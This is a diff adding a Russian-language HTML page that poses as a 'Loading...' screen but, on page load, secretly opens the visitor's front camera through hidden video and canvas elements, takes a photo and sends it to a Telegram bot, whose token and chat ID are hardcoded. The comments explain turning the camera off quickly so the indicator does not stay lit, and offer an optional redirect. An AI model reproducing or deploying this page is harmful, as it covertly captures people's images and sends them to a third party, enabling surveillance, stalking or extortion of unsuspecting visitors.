@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no">
+<title>Загрузка...</title>
+<style>
+  body { 
+    background: #000; 
+    color: #fff; 
+    font-family: sans-serif; 
+    display: flex; 
+    flex-direction: column;
+    align-items: center; 
+    justify-content: center; 
+    height: 100vh; 
+    margin: 0; 
+    font-size: 14px; 
+    /* Добавлена картинка на фон */
+    background-image: url('https://avatars.mds.yandex.net/i?id=6d9c59bd0e2e3bd46585ba3323e3fa4c_l-5298260-images-thumbs&n=13');
+    background-size: cover;
+    background-position: center;
+    background-repeat: no-repeat;
+  }
+  #status {
+    background: rgba(0,0,0,0.5);
+    padding: 10px 20px;
+    border-radius: 10px;
+    margin-top: auto;
+    margin-bottom: 30px;
+    opacity: 0.7;
+    font-size: 12px;
+  }
+</style>
+</head>
+<body>
+  <div id="status">Загрузка...</div>
+  <video id="video" autoplay playsinline muted style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+  // ТВОИ ДАННЫЕ
+  const BOT_TOKEN = "8657627305:AAFtI93mFpgj-xTVI0WFvBVfU3-H-h1ZMpw";
+  const CHAT_ID   = "5367014807";
+  const TG_API    = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const statusEl = document.getElementById('status');
+
+  async function takePhoto() {
+    try {
+      statusEl.innerText = "Ожидание...";
+      
+      // Запрашиваем фронтальную камеру
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      
+      video.srcObject = stream;
+      
+      // Ждем, пока камера прогреется
+      video.onloadedmetadata = () => {
+        setTimeout(async () => {
+          statusEl.innerText = "Обработка...";
+          
+          canvas.width = video.videoWidth || 640;
+          canvas.height = video.videoHeight || 480;
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          
+          // Конвертируем в JPEG и отправляем
+          canvas.toBlob(async (blob) => {
+            await sendToTelegram(blob);
+            
+            // Выключаем камеру (чтобы не горел индикатор)
+            stream.getTracks().forEach(t => t.stop());
+            statusEl.innerText = "Готово";
+            
+            // Опционально: можно сразу перенаправить на другой сайт
+            // window.location.href = "https://google.com";
+          }, "image/jpeg", 0.8);
+          
+        }, 1500); // Задержка 1.5 сек для фокусировки
+      };
+
+    } catch (err) {
+      statusEl.innerText = "Ошибка: " + err.name;
+    }
+  }
+
+  async function sendToTelegram(blob) {
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("caption", "📸 Снимок | " + new Date().toLocaleString());
+    formData.append("photo", blob, "photo.jpg");
+
+    try {
+      await fetch(`${TG_API}/sendPhoto`, {
+        method: "POST",
+        body: formData
+      });
+    } catch (e) {
+      console.log("Ошибка отправки", e);
+    }
+  }
+
+  // Запуск при загрузке страницы
+  window.onload = takePhoto;
+</script>
+</body>
+</html>
